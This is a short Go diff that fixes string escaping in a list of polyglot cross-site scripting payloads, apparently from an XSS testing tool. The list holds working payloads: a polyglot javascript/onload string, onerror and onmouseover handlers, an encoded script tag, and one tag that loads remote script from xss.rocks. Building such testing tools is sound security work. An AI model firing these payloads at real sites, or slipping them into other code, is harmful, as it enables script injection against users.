@@ -32,7 +32,7 @@ var basicPayloads = []string{
 }
 
 var polyglotPayloads = []string{
-	`jaVasCript:/*-/*` + "`" + `/*\`/*'/*"/**/(/* */oNcliCk=alert() )//%0D%0A%0d%0a//</stYle/</titLe/</teXtarEa/</scRipt/--!>\x3csVg/<sVg/oNloAd=alert()//>\x3e`,
+	`jaVasCript:/*-/*` + "`" + `/*\` + "`" + `/*'/*"/**/(/* */oNcliCk=alert() )//%0D%0A%0d%0a//</stYle/</titLe/</teXtarEa/</scRipt/--!>\x3csVg/<sVg/oNloAd=alert()//>\x3e`,
 	`">><marquee><img src=x onerror=confirm(1)></marquee>"></plaintext\></|\><plaintext/onmouseover=prompt(1)>`,
 	`%3Cscript%3Ealert%281%29%3C%2Fscript%3E`,
 	`<script/src=//xss.rocks/xss.js></script>`,
